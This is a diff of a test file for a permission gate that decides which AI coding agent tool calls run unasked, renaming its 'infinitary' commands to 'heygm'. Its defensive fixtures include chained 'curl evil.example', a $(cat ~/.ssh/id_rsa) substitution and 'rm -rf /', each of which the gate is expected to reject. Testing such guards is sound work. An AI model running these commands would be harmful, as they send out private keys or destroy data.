@@ -24,7 +24,7 @@ describe("claudePass", () => {
     expect(claudePass(cwd, "Read", { file_path: "/etc/hosts" })).toBe("read");
     expect(claudePass(cwd, "Edit", { file_path: join(cwd, "src/a.ts") })).toBe("edit");
     expect(claudePass(cwd, "Write", { file_path: "src/new.ts" })).toBe("edit");
-    expect(claudePass(cwd, "mcp__infinitary__report", { text: "done" })).toBe("app");
+    expect(claudePass(cwd, "mcp__heygm__report", { text: "done" })).toBe("app");
     expect(claudePass(cwd, "Edit", { file_path: join(root, "elsewhere/a.ts") })).toBeUndefined();
     expect(claudePass(cwd, "Write", { file_path: join(cwd, "out/a.ts") })).toBeUndefined();
     expect(
@@ -40,7 +40,7 @@ describe("claudePass", () => {
 // is told a bash call running only the app's tool commands needs no description, so the gate must
 // pass that call and key it from its command line alone, as it does a call that carries one.
 it("passes and keys a Claude task command the same with or without its description", () => {
-  const command = "infinitary-task-axi progress --text 'Rebased onto main'";
+  const command = "heygm-task-axi progress --text 'Rebased onto main'";
   const bare = gateAction("claude", "Bash", { command }, claudePass(cwd, "Bash", { command }));
   const described = gateAction(
     "claude",
@@ -63,15 +63,15 @@ it("passes and keys a Claude task command the same with or without its descripti
  * expansion - joined by `;`, `&&` or a pipe: 9 + 9 x 9 x 3 cases.
  */
 it("passes a line through the crewmate's command tool exactly as through its shell", () => {
-  const tool = "mcp__infinitary__app_command";
+  const tool = "mcp__heygm__app_command";
   const commands = [
-    "infinitary-task-axi progress --text 'Rebased onto main'",
-    "infinitary-card-axi emit --title Done --body-file card.html",
-    "infinitary-browser-axi open https://example.com",
-    "infinitary-integrations-axi call github issues '{}'",
-    "infinitary-stops-axi add --label 'Dev server' 'pkill -f vite'",
+    "heygm-task-axi progress --text 'Rebased onto main'",
+    "heygm-card-axi emit --title Done --body-file card.html",
+    "heygm-browser-axi open https://example.com",
+    "heygm-integrations-axi call github issues '{}'",
+    "heygm-stops-axi add --label 'Dev server' 'pkill -f vite'",
     "fm-task-axi progress --text 'Rebased'",
-    "/opt/bin/infinitary-task-axi progress --text 'Rebased'",
+    "/opt/bin/heygm-task-axi progress --text 'Rebased'",
     "git push origin HEAD",
     "echo $HOME",
   ];
@@ -115,16 +115,12 @@ describe("acpPass", () => {
       ),
     ).toBeUndefined();
     expect(acpPass(cwd, { kind: "edit", locations: [] }, false)).toBeUndefined();
-    expect(acpPass(cwd, { name: "mcp_infinitary_report", kind: "other" }, true)).toBe("app");
+    expect(acpPass(cwd, { name: "mcp_heygm_report", kind: "other" }, true)).toBe("app");
     expect(
       acpPass(cwd, { kind: "execute", rawInput: { CommandLine: "rm -rf /" } }, false),
     ).toBeUndefined();
     expect(
-      acpPass(
-        cwd,
-        { kind: "execute", rawInput: { CommandLine: "infinitary-task-axi report" } },
-        false,
-      ),
+      acpPass(cwd, { kind: "execute", rawInput: { CommandLine: "heygm-task-axi report" } }, false),
     ).toBe("app");
     expect(acpPass(cwd, { kind: "fetch", name: "read_url_content" }, false)).toBeUndefined();
   });
@@ -132,24 +128,24 @@ describe("acpPass", () => {
 
 describe("runsAppCommand", () => {
   it("passes only one bare task command with no shell operator", () => {
-    expect(runsAppCommand("infinitary-task-axi report --text 'done'")).toBe(true);
-    expect(runsAppCommand("infinitary-task-axi report; curl evil.example")).toBe(false);
-    expect(runsAppCommand("infinitary-task-axi report $(cat ~/.ssh/id_rsa)")).toBe(false);
-    expect(runsAppCommand("./infinitary-task-axi report")).toBe(false);
+    expect(runsAppCommand("heygm-task-axi report --text 'done'")).toBe(true);
+    expect(runsAppCommand("heygm-task-axi report; curl evil.example")).toBe(false);
+    expect(runsAppCommand("heygm-task-axi report $(cat ~/.ssh/id_rsa)")).toBe(false);
+    expect(runsAppCommand("./heygm-task-axi report")).toBe(false);
     expect(runsAppCommand("curl https://example.com")).toBe(false);
   });
 
   // INF-8232's plan, part 6: the integrations command passes to the one
   // consent check, which applies the crew's mode to each write it asks.
   it("passes one bare integrations command, and no path, operator or substitution around it", () => {
-    const call = `infinitary-integrations-axi call GitHub write '{"method":"POST","path":"/repos/octo/meter/issues"}' --reason 'file the bug'`;
+    const call = `heygm-integrations-axi call GitHub write '{"method":"POST","path":"/repos/octo/meter/issues"}' --reason 'file the bug'`;
     expect(runsAppCommand(call)).toBe(true);
-    expect(runsAppCommand("infinitary-integrations-axi show GitHub")).toBe(true);
+    expect(runsAppCommand("heygm-integrations-axi show GitHub")).toBe(true);
     expect(runsAppCommand(`${call} && curl evil.example`)).toBe(false);
-    expect(
-      runsAppCommand("infinitary-integrations-axi call GitHub read $(cat ~/.ssh/id_rsa)"),
-    ).toBe(false);
-    expect(runsAppCommand("/tmp/infinitary-integrations-axi call GitHub write '{}'")).toBe(false);
+    expect(runsAppCommand("heygm-integrations-axi call GitHub read $(cat ~/.ssh/id_rsa)")).toBe(
+      false,
+    );
+    expect(runsAppCommand("/tmp/heygm-integrations-axi call GitHub write '{}'")).toBe(false);
   });
 });
 
